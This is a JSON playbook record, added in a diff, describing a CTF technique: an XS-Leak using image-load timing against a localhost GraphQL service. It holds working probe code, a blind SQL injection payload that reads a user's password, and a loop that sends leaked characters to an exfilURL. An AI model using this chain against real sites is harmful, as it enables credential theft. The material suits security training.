@@ -1,0 +1,435 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "XS-Leak",
+    "cross-site leak",
+    "image load timing",
+    "GraphQL CSRF"
+  ],
+  "related_techniques": [],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "Bot URL/submission form",
+      "required": true,
+      "source": "challenge"
+    },
+    {
+      "kind": "artifact",
+      "description": "Localhost endpoint and query parameter",
+      "required": true,
+      "source": "source/JS"
+    },
+    {
+      "kind": "output",
+      "description": "Timing oracle and leaked characters",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [
+    {
+      "kind": "tool",
+      "description": "Local HTTP server for payload hosting",
+      "command": "python3 -m http.server 8000",
+      "expected": "server starts"
+    }
+  ],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "Flag characters recovered from timing oracle"
+    ],
+    "artifacts": [
+      "probe.html",
+      "timing log"
+    ],
+    "confidence": "medium; depends on bot behavior"
+  },
+  "failure_modes": [
+    {
+      "symptom": "No timing difference",
+      "likely_cause": "Cache, CSP, or same-site cookies",
+      "alternative": "Try cache probing or error-event timing",
+      "next_technique": "XS-Search"
+    }
+  ],
+  "difficulty_rationale": "Requires the listed tooling and a correctly scoped lab target; steps are mechanical once prerequisites are met.",
+  "estimated_time": {
+    "min_minutes": 15,
+    "max_minutes": 45,
+    "notes": "Assumes authorized lab and tools installed."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "web-xs-leak-timing-solver",
+  "technique_id": "TECH-32A8C3EC554EBECE",
+  "name": "XS-Leak - image-load timing exfiltration against a localhost GraphQL service",
+  "category": "web",
+  "schema_category": "",
+  "subcategory": "client_side",
+  "platform": "Web CTF",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "GraphQL GET",
+    "SQLite/MySQL SLEEP",
+    "CSP",
+    "CORS"
+  ],
+  "description": "Use cross-origin image load timing to infer characters from a localhost-only endpoint, then exfiltrate the flag through the admin bot.",
+  "concept": "Cross-site leak using image onerror timing to turn a localhost-only GraphQL SQL injection into a character-by-character oracle driven by an admin bot.",
+  "objective": "Leak data from a service reachable only by the admin bot using XS-Leaks.",
+  "prerequisites": [
+    "Browser bot",
+    "Attacker-controlled page",
+    "Ability to submit URL to bot"
+  ],
+  "indicators": [
+    "Admin bot visits a submitted URL",
+    "Localhost-only GraphQL endpoint",
+    "HTML injection in a chat/message feature",
+    "Response time depends on a SQL predicate"
+  ],
+  "flag_method": {
+    "method": "Reconstruct leaked characters into the flag",
+    "location": "bot-local service response",
+    "format": "PREFIX{placeholder_body}"
+  },
+  "lessons_learned": [
+    "Image load timing works without CORS.",
+    "GraphQL GET requests can bypass preflight."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "ljagiello/ctf-skills",
+    "url": "https://github.com/ljagiello/ctf-skills/blob/20d182d9377f0467830f314bb0f843cae4dbf55e/ctf-web/client-side.md",
+    "author": "ljagiello",
+    "license": "MIT",
+    "path": "ctf-web/client-side.md",
+    "commit": "20d182d9377f0467830f314bb0f843cae4dbf55e",
+    "retrieved_at": "2026-11-28",
+    "source_urls": [
+      "https://github.com/ljagiello/ctf-skills/blob/20d182d9377f0467830f314bb0f843cae4dbf55e/ctf-web/client-side.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/ljagiello/ctf-skills/blob/20d182d9377f0467830f314bb0f843cae4dbf55e/ctf-web/client-side.md"
+  ],
+  "source_repository": "ljagiello/ctf-skills",
+  "author": "ljagiello",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public source document. Not independently executed in this environment.",
+    "evidence": "",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "source_document",
+    "reviewer": "",
+    "updated_at": "2026-11-28T08:19:39.408191+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public source document. Not independently executed in this environment.",
+  "when": {
+    "signals": [
+      "admin bot",
+      "localhost-only service",
+      "CSP blocks fetch",
+      "cross-site search/timing oracle"
+    ],
+    "not_for": [
+      "Direct SSRF is available; use SSRF instead"
+    ],
+    "services": [
+      "http",
+      "browser"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "confirm-conditions",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm the XS-Leak conditions",
+      "action": "Verify HTML injection, an admin bot, a localhost GraphQL endpoint, and a SQL predicate that can be made time-dependent.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "curl"
+      ],
+      "command": "curl -s 'http://127.0.0.1:<PORT>/graphql?query={__typename}'",
+      "commands": [
+        {
+          "shell": "curl -s 'http://127.0.0.1:<PORT>/graphql?query={__typename}'",
+          "description": "",
+          "expected": "GraphQL responds to GET from localhost"
+        }
+      ],
+      "code": "# Conditions from the source:\n# 1. HTML injection in a chat/message feature\n# 2. Admin bot that visits attacker URLs\n# 3. localhost-only GraphQL endpoint (e.g. 127.0.0.1:1337/graphql)\n# 4. GET requests accepted, so an <img> load needs no CORS preflight",
+      "language": "bash",
+      "tool": "",
+      "expected": "GraphQL responds to GET from localhost",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the endpoint is POST-only, look for another cross-origin oracle or cache probing.",
+      "failure_alternatives": [],
+      "timeout_seconds": 120,
+      "risk": "low"
+    },
+    {
+      "id": "build-timing-probe",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Build the image-load timing probe",
+      "action": "Host a page that loads the GraphQL oracle as an image and measures onerror latency.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "python3"
+      ],
+      "command": "python3 -m http.server 8888",
+      "commands": [
+        {
+          "shell": "python3 -m http.server 8888",
+          "description": "",
+          "expected": "Probe page served on the attacker origin"
+        }
+      ],
+      "code": "const imageLoadTime = (src) => new Promise((resolve) => {\n  const start = performance.now();\n  const img = new Image();\n  img.onload = () => resolve(0);\n  img.onerror = () => resolve(performance.now() - start);\n  img.src = src;\n});\n\nconst xsLeaks = async (query) => {\n  const url = 'http://127.0.0.1:1337/graphql?query=' + encodeURIComponent(query);\n  return (await imageLoadTime(url)) >= 1000;  // SLEEP(1) threshold\n};",
+      "language": "bash",
+      "tool": "",
+      "expected": "Probe page served on the attacker origin",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a script tag or fetch(no-cors) if image loads are blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 120,
+      "risk": "low"
+    },
+    {
+      "id": "extract-character",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Extract the secret character by character",
+      "action": "Inject a SLEEP(1) predicate into the GraphQL SQL query and test candidate characters.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "browser"
+      ],
+      "command": "curl -s -X POST <BOT_URL> -d 'url=http://<ATTACKER>/probe.html'",
+      "commands": [
+        {
+          "shell": "curl -s -X POST <BOT_URL> -d 'url=http://<ATTACKER>/probe.html'",
+          "description": "",
+          "expected": "Timing oracle true for the correct character"
+        }
+      ],
+      "code": "let sqlTemp = `query {\n  RansomChat(enc_id: \"123' and __LEFT__ = __RIGHT__)-- -\")\n  {id, enc_id, message, created_at} }`;\nlet readQueryTemp = `(select sleep(1) from dual where\n  BINARY(SUBSTRING((select password from db.users\n  where username = 'target'),__POS__,1))`;\nlet flag = '';\nfor (let pos = 1; ; pos++) {\n  for (const c of charset) {\n    const readQuery = readQueryTemp.replace('__POS__', pos);\n    const sql = sqlTemp.replace('__LEFT__', readQuery).replace('__RIGHT__', `'${c}'`);\n    if (await xsLeaks(sql)) {\n      flag += c;\n      new Image().src = exfilURL + '?d=' + encodeURIComponent(flag);\n      break;\n    }\n  }\n}",
+      "language": "bash",
+      "tool": "",
+      "expected": "Timing oracle true for the correct character",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Binary-search the charset to reduce bot submissions.",
+      "failure_alternatives": [],
+      "timeout_seconds": 120,
+      "risk": "low"
+    },
+    {
+      "id": "expose-and-submit",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Expose the probe and submit it to the bot",
+      "action": "Tunnel the attacker page, then submit its URL to the admin bot.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "cloudflared"
+      ],
+      "command": "cloudflared tunnel --url http://localhost:8888",
+      "commands": [
+        {
+          "shell": "cloudflared tunnel --url http://localhost:8888",
+          "description": "",
+          "expected": "Public URL reachable by the bot"
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Public URL reachable by the bot",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use any HTTPS tunnel without an interstitial page.",
+      "failure_alternatives": [],
+      "timeout_seconds": 180,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "confirm-conditions",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Confirm the XS-Leak conditions",
+      "action": "Verify HTML injection, an admin bot, a localhost GraphQL endpoint, and a SQL predicate that can be made time-dependent.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "curl"
+      ],
+      "command": "curl -s 'http://127.0.0.1:<PORT>/graphql?query={__typename}'",
+      "commands": [
+        {
+          "shell": "curl -s 'http://127.0.0.1:<PORT>/graphql?query={__typename}'",
+          "description": "",
+          "expected": "GraphQL responds to GET from localhost"
+        }
+      ],
+      "code": "# Conditions from the source:\n# 1. HTML injection in a chat/message feature\n# 2. Admin bot that visits attacker URLs\n# 3. localhost-only GraphQL endpoint (e.g. 127.0.0.1:1337/graphql)\n# 4. GET requests accepted, so an <img> load needs no CORS preflight",
+      "language": "bash",
+      "tool": "",
+      "expected": "GraphQL responds to GET from localhost",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If the endpoint is POST-only, look for another cross-origin oracle or cache probing.",
+      "failure_alternatives": [],
+      "timeout_seconds": 120,
+      "risk": "low"
+    },
+    {
+      "id": "build-timing-probe",
+      "order": 2,
+      "phase": "exploitation",
+      "title": "Build the image-load timing probe",
+      "action": "Host a page that loads the GraphQL oracle as an image and measures onerror latency.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "python3"
+      ],
+      "command": "python3 -m http.server 8888",
+      "commands": [
+        {
+          "shell": "python3 -m http.server 8888",
+          "description": "",
+          "expected": "Probe page served on the attacker origin"
+        }
+      ],
+      "code": "const imageLoadTime = (src) => new Promise((resolve) => {\n  const start = performance.now();\n  const img = new Image();\n  img.onload = () => resolve(0);\n  img.onerror = () => resolve(performance.now() - start);\n  img.src = src;\n});\n\nconst xsLeaks = async (query) => {\n  const url = 'http://127.0.0.1:1337/graphql?query=' + encodeURIComponent(query);\n  return (await imageLoadTime(url)) >= 1000;  // SLEEP(1) threshold\n};",
+      "language": "bash",
+      "tool": "",
+      "expected": "Probe page served on the attacker origin",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use a script tag or fetch(no-cors) if image loads are blocked.",
+      "failure_alternatives": [],
+      "timeout_seconds": 120,
+      "risk": "low"
+    },
+    {
+      "id": "extract-character",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Extract the secret character by character",
+      "action": "Inject a SLEEP(1) predicate into the GraphQL SQL query and test candidate characters.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "browser"
+      ],
+      "command": "curl -s -X POST <BOT_URL> -d 'url=http://<ATTACKER>/probe.html'",
+      "commands": [
+        {
+          "shell": "curl -s -X POST <BOT_URL> -d 'url=http://<ATTACKER>/probe.html'",
+          "description": "",
+          "expected": "Timing oracle true for the correct character"
+        }
+      ],
+      "code": "let sqlTemp = `query {\n  RansomChat(enc_id: \"123' and __LEFT__ = __RIGHT__)-- -\")\n  {id, enc_id, message, created_at} }`;\nlet readQueryTemp = `(select sleep(1) from dual where\n  BINARY(SUBSTRING((select password from db.users\n  where username = 'target'),__POS__,1))`;\nlet flag = '';\nfor (let pos = 1; ; pos++) {\n  for (const c of charset) {\n    const readQuery = readQueryTemp.replace('__POS__', pos);\n    const sql = sqlTemp.replace('__LEFT__', readQuery).replace('__RIGHT__', `'${c}'`);\n    if (await xsLeaks(sql)) {\n      flag += c;\n      new Image().src = exfilURL + '?d=' + encodeURIComponent(flag);\n      break;\n    }\n  }\n}",
+      "language": "bash",
+      "tool": "",
+      "expected": "Timing oracle true for the correct character",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Binary-search the charset to reduce bot submissions.",
+      "failure_alternatives": [],
+      "timeout_seconds": 120,
+      "risk": "low"
+    },
+    {
+      "id": "expose-and-submit",
+      "order": 4,
+      "phase": "exploitation",
+      "title": "Expose the probe and submit it to the bot",
+      "action": "Tunnel the attacker page, then submit its URL to the admin bot.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [
+        "cloudflared"
+      ],
+      "command": "cloudflared tunnel --url http://localhost:8888",
+      "commands": [
+        {
+          "shell": "cloudflared tunnel --url http://localhost:8888",
+          "description": "",
+          "expected": "Public URL reachable by the bot"
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Public URL reachable by the bot",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Use any HTTPS tunnel without an interstitial page.",
+      "failure_alternatives": [],
+      "timeout_seconds": 180,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "browser admin bot",
+    "python3 http.server",
+    "cloudflared",
+    "curl"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [
+    {
+      "kind": "source_import",
+      "source_url": "https://github.com/ljagiello/ctf-skills/blob/20d182d9377f0467830f314bb0f843cae4dbf55e/ctf-web/client-side.md",
+      "name": "XS-Leak - image-load timing exfiltration against a localhost GraphQL service",
+      "validation_status": "imported",
+      "action": "review_source_import",
+      "at": "2026-11-28T00:00:00Z",
+      "note": "New solver-grade technique imported from public source; confirm accuracy and test in an authorized lab before promoting."
+    }
+  ],
+  "created_at": "2026-11-28T08:19:39.408426+00:00",
+  "updated_at": "2026-11-28T08:23:35.571632+00:00"
+}
